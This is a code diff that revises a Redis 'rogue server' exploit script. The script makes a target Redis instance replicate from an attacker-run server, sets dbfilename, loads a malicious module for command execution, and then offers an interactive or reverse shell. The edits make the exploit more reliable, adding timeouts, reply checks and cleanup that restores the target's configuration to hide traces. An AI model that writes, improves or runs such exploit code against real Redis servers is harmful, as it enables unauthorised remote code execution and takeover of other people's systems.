@@ -1,0 +1,136 @@
+diff --git a/redis-rogue-server.py b/redis-rogue-server.py
+index ea0cbbe..ff64893 100755
+--- a/redis-rogue-server.py
++++ b/redis-rogue-server.py
+@@ -52,7 +52,7 @@ def din(sock, cnt=4096):
+             print(f"\033[1;34;40m[->]\033[0m {msg}")
+         else:
+             print(f"\033[1;34;40m[->]\033[0m {msg[:80]}......{msg[-80:]}")
+-    return msg.decode('gb18030')
++    return msg.decode('utf-8', errors='replace')
+ 
+ def dout(sock, msg):
+     global verbose
+@@ -73,6 +73,7 @@ class Remote:
+         self._host = rhost
+         self._port = rport
+         self._sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
++        self._sock.settimeout(15)
+         self._sock.connect((self._host, self._port))
+ 
+     def send(self, msg):
+@@ -96,7 +97,8 @@ class RogueServer:
+         self._host = lhost
+         self._port = lport
+         self._sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+-        self._sock.bind(('0.0.0.0', self._port))
++        self._sock.settimeout(15)
++        self._sock.bind((self._host, self._port))
+         self._sock.listen(10)
+ 
+     def close(self):
+@@ -158,36 +160,71 @@ def cleanup(remote):
+     remote.do("MODULE UNLOAD system")
+ 
+ def runserver(rhost, rport, lhost, lport, passwd):
+-    # expolit
+     remote = Remote(rhost, rport)
+-    info("Setting master...")
+-    # auth 
+     if passwd:
+-    	info("Authenticating...")
+-    	remote.do(f"AUTH {passwd}")
+-    remote.do(f"SLAVEOF {lhost} {lport}")
+-    info("Setting dbfilename...")
+-    remote.do(f"CONFIG SET dbfilename {SERVER_EXP_MOD_FILE}")
+-    sleep(2)
+-    rogue = RogueServer(lhost, lport)
+-    rogue.exp()
+-    sleep(2)
+-    info("Loading module...")
+-    remote.do(f"MODULE LOAD ./{SERVER_EXP_MOD_FILE}")
+-    info("Temerory cleaning up...")
+-    remote.do("SLAVEOF NO ONE")
+-    remote.do("CONFIG SET dbfilename dump.rdb")
+-    remote.shell_cmd(f"rm ./{SERVER_EXP_MOD_FILE}")
+-    rogue.close()
+-
+-    # Operations here
+-    choice = input("What do u want, [i]nteractive shell or [r]everse shell: ")
+-    if choice.startswith("i"):
+-        interact(remote)
+-    elif choice.startswith("r"):
+-        reverse(remote)
+-
+-    cleanup(remote)
++        reply = remote.do(f"AUTH {passwd}")
++        if not reply.startswith("+OK"):
++            raise RuntimeError(f"Redis AUTH failed: {reply.strip()}")
++
++    role = remote.do("INFO replication")
++    if "role:master" not in role:
++        raise RuntimeError("Refusing to alter a Redis instance that is already a replica")
++    config_reply = remote.do("CONFIG GET dbfilename").split("\r\n")
++    if len(config_reply) < 5 or config_reply[2] != "dbfilename":
++        raise RuntimeError("Cannot determine the original dbfilename")
++    original_dbfilename = config_reply[4]
++
++    changed_role = False
++    loaded = False
++    rogue = None
++    try:
++        reply = remote.do(f"SLAVEOF {lhost} {lport}")
++        if not reply.startswith("+OK"):
++            raise RuntimeError(f"SLAVEOF failed: {reply.strip()}")
++        changed_role = True
++
++        reply = remote.do(f"CONFIG SET dbfilename {SERVER_EXP_MOD_FILE}")
++        if not reply.startswith("+OK"):
++            raise RuntimeError(f"CONFIG SET failed: {reply.strip()}")
++        sleep(2)
++
++        rogue = RogueServer(lhost, lport)
++        rogue.exp()
++        sleep(2)
++
++        reply = remote.do(f"MODULE LOAD ./{SERVER_EXP_MOD_FILE}")
++        if not reply.startswith("+OK"):
++            raise RuntimeError(f"MODULE LOAD failed: {reply.strip()}")
++        loaded = True
++
++        reply = remote.do("SLAVEOF NO ONE")
++        if reply.startswith("+OK"):
++            changed_role = False
++        reply = remote.do(f"CONFIG SET dbfilename {original_dbfilename}")
++        if not reply.startswith("+OK"):
++            raise RuntimeError(f"dbfilename restore failed: {reply.strip()}")
++        remote.shell_cmd(f"rm ./{SERVER_EXP_MOD_FILE}")
++        rogue.close()
++        rogue = None
++
++        choice = input("What do u want, [i]nteractive shell or [r]everse shell: ")
++        if choice.startswith("i"):
++            interact(remote)
++        elif choice.startswith("r"):
++            reverse(remote)
++    finally:
++        for command in (
++            "SLAVEOF NO ONE" if changed_role else None,
++            f"CONFIG SET dbfilename {original_dbfilename}",
++            "MODULE UNLOAD system" if loaded else None,
++        ):
++            if command:
++                try:
++                    remote.do(command)
++                except Exception as exc:
++                    error(f"Cleanup failed for {command!r}: {exc!r}")
++        if rogue is not None:
++            rogue.close()
+ 
+ if __name__ == '__main__':
+     print(BANNER)
+@@ -225,3 +262,4 @@ if __name__ == '__main__':
+         runserver(options.rh, options.rp, options.lh, options.lp, options.rpasswd)
+     except Exception as e:
+         error(repr(e))
++        sys.exit(1)
